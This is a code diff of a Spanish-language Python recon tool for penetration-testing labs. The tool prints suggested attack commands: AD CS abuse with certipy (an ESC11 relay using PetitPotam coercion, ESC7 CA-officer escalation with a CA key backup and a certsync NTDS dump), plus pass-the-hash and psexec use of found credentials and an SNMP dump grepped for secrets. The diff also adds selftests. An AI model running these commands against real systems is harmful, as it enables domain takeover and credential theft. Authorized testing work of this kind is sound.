+                        f"certipy find -u {shlex.quote(u + '@' + domain)} {shown_sec} -dc-ip {ip} -ns {ip} -enabled "
+                        "-hide-admins -json -output adcs   # dump JSON (adcs_Certipy.json) de plantillas HABILITADAS "
+                        "ocultando solo-admin — revisa ESCs que -vulnerable no marque (paso MANUAL)")
                     # ESC1 + MachineAccountQuota>0: certipy find NO dice a qué grupo está
                     # restringida la inscripción de la plantilla (palantir solo extrae el nombre
                     # ESCx de la salida, no la ACL de enrollment) — si el 'certipy req' de arriba
@@ -12196,6 +13371,42 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                             f"administrator. Limpieza: quien crea '{pc}$' NO puede borrarla (solo deshabilitarla) "
                             "hasta tener privilegio suficiente — bórrala entonces con el mismo módulo y "
                             "DELETE=True. Todo paso MANUAL, palantir no encadena nada de esto.")
+                    # G6: ESC11 — relay NTLM al endpoint RPC (ICPR) de la CA sin cifrado forzado.
+                    # Necesita COACCIÓN de una cuenta de equipo/DC (PetitPotam/Coercer) hacia el host
+                    # del atacante; certipy relay reenvía esa autenticación a la CA para que emita un
+                    # cert de la víctima. Paso activo (coerción) → solo sugerencia.
+                    if "ESC11" in escs:
+                        res["next"].append(
+                            f"certipy relay -target 'rpc://{ip}' -ca {_ca0}   # ESC11: relay NTLM al RPC/ICPR de la "
+                            "CA — coacciona a una cuenta de equipo/DC (PetitPotam/Coercer) hacia tu host para que su "
+                            "autenticación emita un cert; luego 'certipy auth -pfx <victima>.pfx' (paso MANUAL/activo)")
+                    # G7: ESC13 — la plantilla tiene una Issuance Policy ligada a un grupo AD
+                    # (msDS-OIDToGroupLink): el cert emitido CONCEDE la pertenencia a ese grupo al
+                    # autenticar. No hay flag especial — se pide normal y el OID/grupo se ve en la
+                    # salida de 'certipy find'. (NO se inventa un '-oids' que certipy no tiene.)
+                    if "ESC13" in escs:
+                        res["next"].append(
+                            f"certipy req -u {shlex.quote(u + '@' + domain)} {shown_sec} -ca {_ca0} -template {_tpl0} "
+                            f"-dc-ip {ip}   # ESC13: la plantilla liga una issuance policy a un grupo AD (OID "
+                            "msDS-OIDToGroupLink); el cert emitido concede ESA pertenencia al autenticar — mira el "
+                            "OID/grupo exacto en la salida de 'certipy find' (paso MANUAL)")
+                    # ESC7 (+ G8 certsync): eres CA manager (ManageCA/ManageCertificates). Flujo
+                    # multi-paso con 'certipy ca' (add-officer → habilitar SubCA → pedir → aprobar tu
+                    # propia petición). Con la clave de la CA respaldada ('certipy ca -backup') puedes
+                    # forjar certs y volcar el NTDS completo SIN DRSUAPI con certsync (golden cert).
+                    # Todo activo/cualitativo → solo sugerencia, nunca encadenado.
+                    if "ESC7" in escs:
+                        res["next"].append(
+                            f"certipy ca -u {shlex.quote(u + '@' + domain)} {shown_sec} -dc-ip {ip} -ca {_ca0} "
+                            f"-add-officer {shlex.quote(u or 'user')}   # ESC7: eres CA manager — añádete officer, "
+                            "luego '-enable-template SubCA', 'certipy req ... -template SubCA' (dará denegado → saca "
+                            "el request ID), 'certipy ca ... -issue-request <ID>' y 'certipy req ... -retrieve <ID>' "
+                            "(cadena MANUAL)")
+                        res["next"].append(
+                            f"certipy ca -u {shlex.quote(u + '@' + domain)} {shown_sec} -dc-ip {ip} -ca {_ca0} -backup   "
+                            f"# ESC7 (G8): respalda cert+clave de la CA; con ellos, certsync -u {shlex.quote(u)} -p PASS "
+                            f"-d {domain} -dc-ip {ip} -dns-tcp vuelca TODO el NTDS forjando golden certs (sin DRSUAPI) "
+                            "— PASS placeholder, paso MANUAL/cualitativo")
                 elif re.search(r"Certificate Authorities", out or ""):
                     res["findings"].append(("info", "AD CS presente (hay CA) pero 'certipy find -vulnerable' no marcó plantillas vulnerables evidentes"))
             elif certipy and not domain:
@@ -12204,6 +13415,11 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                     "AD CS: plantillas vulnerables (ESC1-8) — dominio aún no confirmado en este punto, sustituye DOMINIO")
             else:
                 res["missing"].append("certipy")
+                # G3: sin certipy, pero con ldapsearch (dependencia ya existente) + dominio conocido
+                # → enum de plantillas AD CS por LDAP puro (ldapsearch + nxc -M adcs + msf
+                # ldap_esc_vulnerable_cert_finder). Solo SUGERENCIAS (texto), nada se ejecuta aquí.
+                if domain and have("ldapsearch"):
+                    res["next"].extend(_adcs_ldap_recon_cmds(ip, u, domain))
             # ACLs de objetos de alto valor (dacledit -action read, impacket): SOLO LECTURA, no
             # se parsea aquí (sería decodificar un SECURITY_DESCRIPTOR binario en Python puro,
             # ver el comentario del DCSync-rights check justo abajo sobre por qué se evita) —
@@ -12321,6 +13537,14 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
             # Con UNA credencial de dominio válida, el siguiente paso de oro es BloodHound
             # (rutas de ataque a Domain Admin). Solo sugerencia (PASS placeholder, no el secreto).
             res["next"].append(f"nxc ldap {ip} -u {shlex.quote(u)} -p PASS --bloodhound -c All --dns-server {ip}   # recolecta para BloodHound (rutas a Domain Admin)")
+            # ldeep: volcado LDAP OFFLINE de un tiro (users/groups/deleg/gpo/trusts/adcs → ~40 JSON) sin
+            # neo4j — alternativa/complemento a BloodHound para labs sin GUI o para grep rápido (idea de linWinPwn).
+            _dom = domain or "DOMINIO"
+            _ldeep_out = str(base / "ldeep") if base else "ldeep_out"
+            res["next"].append(f"ldeep ldap -u {shlex.quote(u)} -p PASS -d {_dom} -s ldap://{ip} all {_ldeep_out}   # volcado LDAP OFFLINE completo (sin neo4j) — alternativa/complemento a BloodHound")
+            # SCCM/MECM: superficie de escalada/lateral muy común que el recon AD clásico ignora. Enum pasiva
+            # por LDAP (contenedor System Management); si aparece, sccmhunter enumera MPs/sitios (recon, no explota).
+            res["next"].append(f"nxc ldap {ip} -u {shlex.quote(u)} -p PASS -M sccm   # ¿SCCM/MECM en el dominio? enum pasiva (luego: sccmhunter find -u .. -p PASS -d {_dom} -dc-ip {ip})")
     finally:
         if sec_file:
             try:
@@ -12848,8 +14072,13 @@ def brutespray_extra_creds_check(ip, services, creds, bulk=None, base=None):
                     label = h["user"]
                 else:
                     label = "ver salida cruda"
-                res["findings"].append(("alta",
-                    f"{scheme.upper()} ({port}): credencial válida (brutespray) — «{label}»"))
+                _bs_f = f"{scheme.upper()} ({port}): credencial válida (brutespray) — «{label}»"
+                res["findings"].append(("alta", _bs_f))
+                if proto == "snmp":
+                    _attach_cmd(res, _bs_f, [
+                        f"snmpbulkwalk -v2c -c {h['user']} {ip} | tee snmp.txt ; grep -iE 'pass|user|cred|key' snmp.txt   # community válida: vuelca el MIB y busca secretos"])
+                else:
+                    _attach_cmd(res, _bs_f, [_cred_use_cmd(scheme, ip, h["user"], h["password"], port=port)])
     return results
 
 
@@ -13026,7 +14255,9 @@ def _reuse_chain(ip, buckets, proto_meta, res_by_proto, cred_pool, tried, enrich
                         _dump_sam_lsa(res, nxc, ip, u, secret, port, dp, local_auth=local_auth, is_hash=ch, pool=cred_pool,
                                       domain=domain)
                 else:
-                    res["findings"].append(("alta", f"{np.upper()}: credencial reutilizada VÁLIDA — «{cred_disp}»"))
+                    _reusecred_f = f"{np.upper()}: credencial reutilizada VÁLIDA — «{cred_disp}»"
+                    res["findings"].append(("alta", _reusecred_f))
+                    _attach_cmd(res, _reusecred_f, [_cred_use_cmd(np, ip, u, secret, is_hash=ch, port=port)])
                 if np in ("smb", "ldap") and np not in enriched:
                     enriched.add(np)
                     _creds_enum(res, nxc, np, ip, u, secret, ch, local_auth, is_dc, port, dp, base, ad_seen, domain)
@@ -13191,7 +14422,9 @@ def provided_creds_check(ip, services, creds, bulk=None, local_auth=False, is_ha
                     _step(res, shown, ok, safe_out,
                           note=f"probar la credencial aportada «{masked}» por {np.upper()} (1 intento, confirmado con SELECT 1)")
                     if ok:
-                        res["findings"].append(("alta", f"{np.upper()}: credencial aportada válida — «{masked_real}»"))
+                        _dbcred_f = f"{np.upper()}: credencial aportada válida — «{masked_real}»"
+                        res["findings"].append(("alta", _dbcred_f))
+                        _attach_cmd(res, _dbcred_f, [_cred_use_cmd(np, ip, u, p, port=port)])
                         _db_enum(res, np, ip, port, u, p, base)
             continue
         res_by_proto[np] = res
@@ -13231,7 +14464,10 @@ def provided_creds_check(ip, services, creds, bulk=None, local_auth=False, is_ha
                                 "cruda de nxc para encadenar el volcado SAM/LSA automático — hazlo a mano: "
                                 f"nxc smb {ip} -u <user> -p <pass> --sam / --lsa"))
                 else:
-                    res["findings"].append(("alta", f"{np.upper()}: credencial del spray válida — «{label}»"))
+                    _spraycred_f = f"{np.upper()}: credencial del spray válida — «{label}»"
+                    res["findings"].append(("alta", _spraycred_f))
+                    if hit["user"]:
+                        _attach_cmd(res, _spraycred_f, [_cred_use_cmd(np, ip, hit["user"], hit["password"], is_hash=is_hash, port=port)])
                 # Credencial VÁLIDA del spray → misma enumeración CON ella que en el modo 1-a-1
                 # (--shares/--users/--pass-pol/--rid-brute por SMB, roasting por LDAP…). Antes
                 # esto solo pasaba con --user/--pass o --creds-file: el caso más común de
@@ -13368,7 +14604,9 @@ def provided_creds_check(ip, services, creds, bulk=None, local_auth=False, is_ha
                     _dump_sam_lsa(res, nxc, ip, u, p, port, dp, local_auth=local_auth, is_hash=is_hash, pool=cred_pool,
                                   domain=domain)
             elif ok:
-                res["findings"].append(("alta", f"{np.upper()}: credencial aportada válida — «{masked}»"))
+                _provcred_f = f"{np.upper()}: credencial aportada válida — «{masked}»"
+                res["findings"].append(("alta", _provcred_f))
+                _attach_cmd(res, _provcred_f, [_cred_use_cmd(np, ip, u, p, is_hash=is_hash, port=port)])
             # Credencial VÁLIDA → enumeración de SOLO LECTURA CON ella (shares/usuarios/grupos/
             # roasting), que es justo lo que el operador espera de -u/-p/-H. 1 vez por protocolo.
             if (ok or pwn) and np in ("smb", "ldap") and np not in enriched:
@@ -14200,6 +15438,11 @@ def print_run_summary(ip, name, base, services, host, footprints, vulns, elapsed
                 ("media", C_YELLOW, "medias"), ("info", C_BLUE, "info"), ("baja", C_GREY, "bajas")]
     chunks = [f"{col}{counts[k]} {lbl}{C_RESET}" for k, col, lbl in sev_disp if counts.get(k)]
     lines.append("Hallazgos: " + (" · ".join(chunks) if chunks else f"{C_GREY}ninguno destacado{C_RESET}"))
+    _pt = _posture_score(findings)
+    _pcol = {"buena": C_GREEN, "media": C_YELLOW, "alta": C_RED,
+             "critica": C_RED + C_BOLD}.get(_pt["band"], C_GREY)
+    lines.append(f"Exposición: {_pcol}{_pt['score']}/100 ({_pt['band']}){C_RESET}   "
+                 f"{C_GREY}· heurística de triage, no compromiso confirmado{C_RESET}")
     wins = quick_wins(footprints, vulns)
     if wins:
         w = wins[0]
@@ -14605,12 +15848,14 @@ def build_html(ip, services, host, footprints, vulns, domains, web_hits, vhosts,
 
     n_crit = sum(1 for s, _ in all_findings if s == "critica")
     n_protos = len(_group_footprints_by_protocol(footprints))
+    _pt = _posture_score(all_findings)
     cards = [
         ("Puertos abiertos", len(services)),
         ("Protocolos", n_protos),
         ("Críticas", n_crit),
         ("Altas", n_alta),
         ("Hallazgos", len(all_findings)),
+        (f"Exposición · {_pt['band']}", f"{_pt['score']}/100"),
     ]
     cards_html = "".join(
         f'<div class="card"><div class="n">{n}</div><div class="l">{_h(l)}</div></div>'
@@ -14834,6 +16079,34 @@ def build_html(ip, services, host, footprints, vulns, domains, web_hits, vhosts,
         for sid, label, cnt in toc)
     nav_html = f'<nav class="toc"><span class="lbl">Ir a:</span>{toc_links}</nav>' if len(toc) > 1 else ""
 
+    _mitre = _mitre_tags(all_findings)
+    if _mitre:
+        _rows_m = "".join(
+            f'<tr><td>{_h(t["name"])}</td><td><code>{_h(t["id"])}</code></td><td>{t["n"]}</td></tr>'
+            for t in _mitre)
+        mitre_html = ('<details id="sec-mitre"><summary>Apéndice · MITRE ATT&amp;CK '
+                      f'<span class="pill">{len(_mitre)}</span></summary><div class="body">'
+                      '<p class="miss">Mapeo heurístico hallazgo→técnica (por patrón); orientativo, no exhaustivo.</p>'
+                      '<table><tr><th>Técnica</th><th>ID</th><th>Hallazgos</th></tr>'
+                      f'{_rows_m}</table></div></details>')
+    else:
+        mitre_html = ""
+    method_html = ('<details id="sec-method"><summary>Apéndice · Metodología de severidad</summary>'
+                   '<div class="body"><ul>'
+                   + "".join(f"<li>{_h(_ln)}</li>" for _ln in _SEVERITY_METHOD_LINES)
+                   + "</ul></div></details>")
+    _esc_ref = _adcs_esc_ref_lines(all_findings)
+    if _esc_ref:
+        _rows_esc = "".join(f'<tr><td><code>{_h(_c)}</code></td><td>{_h(_d)}</td></tr>' for _c, _d in _esc_ref)
+        adcs_html = ('<details id="sec-adcs"><summary>Apéndice · AD CS — referencia ESC1-ESC16 '
+                     f'<span class="pill">{len(_esc_ref)}</span></summary><div class="body">'
+                     '<p class="miss">Qué significa cada código que marca \'certipy find\'. Referencia '
+                     'para el operador, no un hallazgo: solo aparece porque este run detectó AD CS.</p>'
+                     '<table><tr><th>ESC</th><th>Qué es</th></tr>'
+                     f'{_rows_esc}</table></div></details>')
+    else:
+        adcs_html = ""
+
     return f"""<!DOCTYPE html>
 <html lang="es"><head><meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">{refresh_meta}
@@ -14864,6 +16137,9 @@ def build_html(ip, services, host, footprints, vulns, domains, web_hits, vhosts,
   {vuln_html}
   {web_html}
   {host_html}
+  {mitre_html}
+  {adcs_html}
+  {method_html}
   <footer>palantir.py v{__version__} · recon guiado por Nmap · uso solo en objetivos autorizados (labs HTB/CPTS)</footer>
 </div>
 <script>{HTML_JS}</script>
@@ -14871,7 +16147,13 @@ def build_html(ip, services, host, footprints, vulns, domains, web_hits, vhosts,
 
 
 def _md_esc(s):
-    return str(s).replace("|", "\\|").replace("\n", " ")
+    # Escapa lo que, a partir de datos de scan NO confiables (banners, hostnames, cuerpos HTTP),
+    # puede romper o inyectar en Markdown: el pipe de tabla y los saltos de línea, y además los
+    # backticks (rompen code-spans) y < > — muchos renderers (GitHub, pandoc, VS Code) interpretan
+    # HTML inline en Markdown, así que un banner '<img src=x onerror=...>' se ejecutaría al abrir el
+    # report.md. El informe HTML ya escapaba con _h(); esto alinea el camino Markdown.
+    return (str(s).replace("|", "\\|").replace("\n", " ")
+            .replace("`", "\\`").replace("<", "&lt;").replace(">", "&gt;"))
 
 
 def build_markdown(ip, services, host, footprints, vulns, domains, web_hits, vhosts, extra_domain, when,
@@ -14918,7 +16200,10 @@ def build_markdown(ip, services, host, footprints, vulns, domains, web_hits, vho
         _summary = " · ".join(f"{_sc[k]} {lbl}" for k, lbl in
                               (("critica", "críticas"), ("alta", "altas"), ("media", "medias"),
                                ("info", "info"), ("baja", "bajas")) if _sc.get(k))
+        _pt = _posture_score(all_findings)
         L += [f"## Hallazgos ({len(all_findings)})", ""]
+        L += [f"**Exposición:** {_pt['score']}/100 ({_pt['band']}) "
+              "_— heurística de triage sobre señales detectadas, no es compromiso confirmado_", ""]
         if _summary:
             L += [f"_{_summary}_", ""]
         L += ["| Sev | Hallazgo |", "|---|---|"]
@@ -14951,7 +16236,7 @@ def build_markdown(ip, services, host, footprints, vulns, domains, web_hits, vho
             if multi and label:
                 L.append(f"### {label}")
             for s, t in _findings_grouped(fpr["findings"]):
-                L.append(f"- **[{s}]** {t}")
+                L.append(f"- **[{s}]** {_md_esc(t)}")   # texto de hallazgo = puede traer banner/host no confiable
             if fpr["next"]:
                 L += ["", "**Siguientes pasos:**"]
                 for n in fpr["next"]:
@@ -14997,6 +16282,29 @@ def build_markdown(ip, services, host, footprints, vulns, domains, web_hits, vho
                 L.append(f"### vhosts ({hn})")
                 L += _rows
                 L.append("")
+
+    _mitre = _mitre_tags(all_findings)
+    if _mitre:
+        L += ["## Apéndice · MITRE ATT&CK", "",
+              "_Mapeo heurístico hallazgo→técnica (por patrón); orientativo, no exhaustivo._", "",
+              "| Técnica | ID | Hallazgos |", "|---|---|---|"]
+        for t in _mitre:
+            L.append(f"| {_md_esc(t['name'])} | `{t['id']}` | {t['n']} |")
+        L.append("")
+
+    _esc_ref = _adcs_esc_ref_lines(all_findings)
+    if _esc_ref:
+        L += ["## Apéndice · AD CS — referencia ESC1-ESC16", "",
+              "_Qué significa cada código que marca `certipy find`. Referencia para el operador, no un "
+              "hallazgo: solo aparece porque este run detectó AD CS._", "",
+              "| ESC | Qué es |", "|---|---|"]
+        for _c, _d in _esc_ref:
+            L.append(f"| `{_c}` | {_md_esc(_d)} |")
+        L.append("")
+
+    L += ["## Apéndice · Metodología de severidad", ""]
+    L += [f"- {_md_esc(_ln)}" for _ln in _SEVERITY_METHOD_LINES]
+    L.append("")
 
     L += ["---", "_palantir.py · uso solo en objetivos autorizados (labs HTB/CPTS)_"]
     return "\n".join(L)
@@ -15047,6 +16355,7 @@ def write_reports(base, ip, services, host, footprints, vulns, domains, web_hits
     # agregar o serializar se avisa pero no deja el JSON sin escribir ni tumba el resto.
     try:
         domains_out = sorted(set(domains) | ({extra_domain} if extra_domain else set()))
+        _fin_json = _all_findings(services, host, footprints, vulns)
         data = {
             "target": ip, "name": name or "", "generated": when, "preliminary": preliminary,
             "ports": [{k: p[k] for k in ("port", "proto", "name", "product", "version",
@@ -15076,7 +16385,9 @@ def write_reports(base, ip, services, host, footprints, vulns, domains, web_hits
             "footprints": [{k: v for k, v in fp.items() if not k.startswith("_")}
                            for fp in footprints],
             "vulns": vulns or [],
-            "findings": [{"sev": s, "text": t} for s, t in _all_findings(services, host, footprints, vulns)],
+            "findings": [{"sev": s, "text": t} for s, t in _fin_json],
+            "posture": _posture_score(_fin_json),
+            "mitre": _mitre_tags(_fin_json),
             "domains": domains_out, "web": {str(k): v for k, v in web_hits.items()}, "vhosts": vhosts,
             "phases_done": phases_done or [],
         }
@@ -16269,6 +17580,30 @@ def selftest():
                     [{"port": 2222, "name": "ssh", "scripts": {}}], {}, False)
     assert any("ssh://1.2.3.4:2222" in n for n in _ssh43["next"]), _ssh43["next"]
     assert any(re.search(r"\bssh -p 2222 ", n) for n in _ssh43["next"]), _ssh43["next"]
+
+    # 2.10.0 L1: fp_ssh pasa la salida ssh2-enum-algos por _ssh_algo_findings → Terrapin + ssh-audit.
+    _ssh_algo_svc = [{"port": 22, "proto": "tcp", "name": "ssh", "scripts": {
+        "ssh2-enum-algos": ("encryption_algorithms:\n  chacha20-poly1305@openssh.com\n  aes128-cbc\n"
+                            "mac_algorithms:\n  hmac-sha1\nserver_host_key_algorithms:\n  ssh-rsa\n")}}]
+    _sshL1 = fp_ssh("1.2.3.4", _ssh_algo_svc, _ssh_algo_svc, {}, False)
+    assert any(_s == "media" and "Terrapin" in t for _s, t in _sshL1["findings"]), _sshL1["findings"]
+    assert any("ssh-audit 1.2.3.4" in n for n in _sshL1["next"]), _sshL1["next"]
+
+    # 2.10.0 L2/L4: fp_nfs → NIS de rpcinfo (ypserv) + ruta NFSv4 cuando showmount no da exports.
+    _real_have_nfsL, _real_rc_nfsL, _real_nxc_nfsL = globals()["have"], run_capture, globals()["nxc_bin"]
+    _nfs_svc = [{"port": 2049, "proto": "tcp", "name": "nfs", "scripts": {
+        "rpcinfo": "   program vers proto   port  service\n    100004    2    udp    111  ypserv\n"}},
+                {"port": 111, "proto": "tcp", "name": "rpcbind", "scripts": {}}]
+    globals()["have"], globals()["nxc_bin"] = (lambda *_a, **_k: False), (lambda: None)
+    try:
+        _nfsL = fp_nfs("1.2.3.4", _nfs_svc, _nfs_svc, {}, False)
+    finally:
+        globals()["have"], globals()["run_capture"], globals()["nxc_bin"] = _real_have_nfsL, _real_rc_nfsL, _real_nxc_nfsL
+    assert any(_s == "media" and "NIS" in t and "ypserv" in t for _s, t in _nfsL["findings"]), _nfsL["findings"]
+    assert any("ypcat" in n for n in _nfsL["next"]), _nfsL["next"]            # _nis_recon_cmds (L2)
+    assert any("NFSv4" in t for _s, t in _nfsL["findings"]), _nfsL["findings"]  # L4
+    assert any("mount -t nfs4" in n for n in _nfsL["next"]), _nfsL["next"]
+
     _real_nxcbin43 = nxc_bin
     globals()["nxc_bin"] = lambda: None
     try:
@@ -18022,6 +19357,39 @@ def selftest():
     finally:
         globals()["SHOW_SECRETS"] = True
 
+    # _loot_reuse_cmd: reutilización de credencial/hash SAQUEADO (SAM/LSA/LSASS/apps). El usuario
+    # va SIN el prefijo de dominio (nxc lo infiere); contraseña por '-p', hash por '-H'; respeta
+    # --hide-secrets. Es el comando que quick_wins debe enseñar junto al hallazgo, no los 1ºs del pool.
+    _lr = _loot_reuse_cmd("INLANEFREIGHT\\tpetty", "Winter2024", "10.10.10.5")
+    assert _lr.startswith("nxc smb 10.10.10.5 -u tpetty -p Winter2024") and "--continue-on-success" in _lr, _lr
+    _lrh = _loot_reuse_cmd("svc", "aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0", "10.0.0.1", is_hash=True)
+    assert _lrh.startswith("nxc smb 10.0.0.1 -u svc -H aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0"), _lrh
+    assert "-p ''" in _loot_reuse_cmd("Guest", "", "10.0.0.1")   # contraseña vacía → '-p '''
+    globals()["SHOW_SECRETS"] = False
+    try:
+        assert "-p '***'" in _loot_reuse_cmd("u", "s3cr3t", "10.0.0.1")           # pass enmascarada
+        assert "-H ***" in _loot_reuse_cmd("u", "deadbeef", "10.0.0.1", is_hash=True)  # hash enmascarado
+    finally:
+        globals()["SHOW_SECRETS"] = True
+
+    # _cred_use_cmd: USO de una credencial VÁLIDA según protocolo — forma correcta por servicio.
+    assert _cred_use_cmd("winrm", "10.0.0.1", "admin", "P@ss").startswith("evil-winrm -i 10.0.0.1 -u admin -p P@ss")
+    assert _cred_use_cmd("winrm", "10.0.0.1", "admin", "aabbcc", is_hash=True).startswith("evil-winrm -i 10.0.0.1 -u admin -H aabbcc")
+    assert _cred_use_cmd("ssh", "10.0.0.1", "bob", "x", port=2222).startswith("ssh bob@10.0.0.1 -p 2222")
+    assert "xfreerdp" in _cred_use_cmd("rdp", "10.0.0.1", "bob", "x")
+    assert _cred_use_cmd("smb", "10.0.0.1", "adm", "pw").startswith("impacket-psexec adm:pw@10.0.0.1")
+    assert "-hashes :dead" in _cred_use_cmd("smb", "10.0.0.1", "adm", "dead", is_hash=True)
+    assert _cred_use_cmd("mssql", "10.0.0.1", "sa", "pw").startswith("impacket-mssqlclient sa:pw@10.0.0.1")
+    assert _cred_use_cmd("ftp", "10.0.0.1", "u", "p").startswith("ftp 10.0.0.1")
+    assert _cred_use_cmd("vnc", "10.0.0.1", "", "p", port=5900).startswith("vncviewer 10.0.0.1 5900")
+    assert _cred_use_cmd("imap", "10.0.0.1", "u", "p").startswith("nxc imap 10.0.0.1 -u u -p p")  # genérico
+    globals()["SHOW_SECRETS"] = False
+    try:
+        assert "-p '***'" in _cred_use_cmd("winrm", "10.0.0.1", "u", "s")          # máscara en -p
+        assert "-H ***" in _cred_use_cmd("winrm", "10.0.0.1", "u", "s", is_hash=True)
+    finally:
+        globals()["SHOW_SECRETS"] = True
+
     # fp_mssql: los next-steps usan el placeholder USER:'PASS' (rellenable), NO 'sa:'/'Administrator'
     # fijos — así una credencial válida descubierta rellena el comando del quick-win (bug reportado
     # en vivo: el quick win de MSSQL enseñaba 'sa:'PASS'' aunque la válida era CT059:charlie1).
@@ -18737,6 +20105,27 @@ def selftest():
     assert "Secret123" in _cstep["cmd"]   # el comando GUARDADO/mostrado también lo muestra por defecto (--hide-secrets lo enmascara)
     assert any(sev == "critica" and "ESC1" in t for sev, t in _cfind["findings"])
     assert any("certipy req" in n and "ESC1" in n for n in _cfind["next"])   # sugerencia MANUAL, nunca ejecutado
+    # 2.10.0 G1: el 'certipy req' lleva los nombres REALES de CA/plantilla de la salida (no placeholders)
+    _req_n = next(n for n in _cfind["next"] if "certipy req" in n and "ESC1" in n)
+    assert "corp-DC01-CA" in _req_n and "VulnTemplate" in _req_n
+    assert "CA_NAME" not in _req_n and "TEMPLATE" not in _req_n   # sustituidos de verdad
+    # 2.10.0 G4: -ns apunta al DC (DNS de AD) tanto en el argv REAL como en el comando mostrado
+    assert "-ns" in _certipy_cmds[0] and "-ns 10.0.0.1" in _cstep["cmd"]
+    # 2.10.0 G2: tras 'certipy req', autenticar con el .pfx emitido (hash NT / TGT)
+    assert any("certipy auth -pfx" in n for n in _cfind["next"])
+    # El hallazgo crítico de AD CS lleva su cadena CONCRETA vinculada (_cmd_for: req → auth), para
+    # que quick_wins muestre ESO y no los primeros-N genéricos del pool LDAP (bloodhound/GetNPUsers…).
+    _adcs_key = next(t for s, t in _cfind["findings"] if s == "critica" and "plantilla(s) vulnerable" in t)
+    _adcs_cmds = _cfind.get("_cmd_for", {}).get(_adcs_key, [])
+    assert any("certipy req" in c for c in _adcs_cmds) and any("certipy auth -pfx" in c for c in _adcs_cmds), _adcs_cmds
+    # 2.10.0 G5: variante -json/-enabled/-hide-admins para ESCs no marcados por -vulnerable
+    assert any("-enabled" in n and "-hide-admins" in n and "-json" in n for n in _cfind["next"])
+    # 2.10.0: con credencial LDAP válida, además de BloodHound se sugieren ldeep (volcado offline)
+    # y la enum pasiva de SCCM — ambas con PASS placeholder (nunca el secreto) y dominio ya resuelto.
+    _ldeep_n = next(n for n in _cfind["next"] if "ldeep ldap" in n)
+    _sccm_n = next(n for n in _cfind["next"] if "-M sccm" in n)
+    assert "inlanefreight.local" in _ldeep_n and "PASS" in _ldeep_n and "Secret123" not in _ldeep_n
+    assert "sccmhunter" in _sccm_n and "PASS" in _sccm_n and "Secret123" not in _sccm_n   # placeholder, no el secreto
 
     # Cruce ESC1 + MachineAccountQuota>0: certipy find no dice a qué grupo está restringida la
     # plantilla, así que la sugerencia sale condicionada a "si el certipy req de arriba falla con
@@ -18772,6 +20161,71 @@ def selftest():
     assert "DELETE=True" in _esc1_maq_next[0]
     assert "Secret123" in _esc1_maq_next[0]   # la credencial del operador, en claro por defecto (--hide-secrets la enmascara)
     assert not any("TEMPLATE_DENIED" in n for n in _cfind["next"])   # el fixture SOLO-ESC1 de arriba no la dispara (sin MAQ)
+
+    # 2.10.0 G6/G7/G8: fixture multi-ESC (ESC7/ESC11/ESC13) → relay RPC (ESC11), issuance policy
+    # (ESC13), cadena CA-officer + backup/certsync (ESC7). Todo sugerencia MANUAL, nunca ejecutado.
+    def _fake_ldap_multi_esc(cmd, timeout=None, quiet=False, **kw):
+        if cmd[0] == "FAKE_CERTIPY":
+            return 0, ("[*] Finding certificate templates\n"
+                       "[!] Vulnerable Certificate Templates: ESC7, ESC11, ESC13\n"
+                       "    Template Name                      : WebServer\n"
+                       "[*] Found 1 Certificate Authority(s)\n"
+                       "Certificate Authorities\n    0\n      CA Name  : corp-DC01-CA\n")
+        if any(m in cmd for m in _ENUM_MODS):
+            return 0, "LDAP 10.0.0.1 389 DC01 [+] (enum ok)"
+        return 0, "LDAP 10.0.0.1 389 DC01 [+] inlanefreight\\wwhite:Secret123"
+
+    globals()["nxc_bin"], globals()["run_capture"], globals()["certipy_bin"] = (
+        (lambda: "FAKE_NXC"), _fake_ldap_multi_esc, (lambda: "FAKE_CERTIPY"))
+    try:
+        _meres = provided_creds_check("10.0.0.1", [{"port": 389, "name": "ldap"}, {"port": 88, "name": "kerberos-sec"}],
+                                      [("wwhite", "Secret123")], domain="inlanefreight.local")
+    finally:
+        globals()["nxc_bin"], globals()["run_capture"], globals()["certipy_bin"] = (
+            _real_nxc_bin2, _real_run_capture, _real_certipy_bin)
+    _mefind = next(r for r in _meres if r["proto"] == "reuse-ldap")
+    assert any("certipy relay" in n and "rpc://10.0.0.1" in n and "corp-DC01-CA" in n for n in _mefind["next"])   # ESC11
+    assert any("ESC13" in n and "msDS-OIDToGroupLink" in n and "WebServer" in n for n in _mefind["next"])          # ESC13
+    assert any("-add-officer" in n and "corp-DC01-CA" in n for n in _mefind["next"])                               # ESC7
+    assert any("-backup" in n and "certsync" in n for n in _mefind["next"])                                        # ESC7 G8
+    assert not any("-oids" in n for n in _mefind["next"])   # NO se inventa un flag que certipy no tiene
+    assert not any("TEMPLATE_DENIED" in n for n in _mefind["next"])   # sin ESC1 → la rama MAQ no dispara
+
+    # 2.10.0 G3: SIN certipy pero con ldapsearch + dominio → enum AD CS por LDAP puro (3 comandos:
+    # ldapsearch pKICertificateTemplate + nxc -M adcs + msf ldap_esc_vulnerable_cert_finder), con PASS
+    # placeholder (nunca el secreto del operador). Si no hay ldapsearch, NO sale nada de esto.
+    def _fake_ldap_no_certipy(cmd, timeout=None, quiet=False, **kw):
+        if any(m in cmd for m in _ENUM_MODS):
+            return 0, "LDAP 10.0.0.1 389 DC01 [+] (enum ok)"
+        return 0, "LDAP 10.0.0.1 389 DC01 [+] inlanefreight\\wwhite:Secret123"
+
+    globals()["nxc_bin"], globals()["run_capture"], globals()["certipy_bin"], globals()["have"] = (
+        (lambda: "FAKE_NXC"), _fake_ldap_no_certipy, (lambda: None), (lambda t: t == "ldapsearch"))
+    try:
+        _g3res = provided_creds_check("10.0.0.1", [{"port": 389, "name": "ldap"}, {"port": 88, "name": "kerberos-sec"}],
+                                      [("wwhite", "Secret123")], domain="inlanefreight.local")
+    finally:
+        globals()["nxc_bin"], globals()["run_capture"], globals()["certipy_bin"], globals()["have"] = (
+            _real_nxc_bin2, _real_run_capture, _real_certipy_bin, have)
+    _g3find = next(r for r in _g3res if r["proto"] == "reuse-ldap")
+    assert "certipy" in _g3find["missing"]
+    _adcs_ldap = [n for n in _g3find["next"]
+                  if "pKICertificateTemplate" in n or "-M adcs" in n or "ldap_esc_vulnerable_cert_finder" in n]
+    assert len(_adcs_ldap) == 3
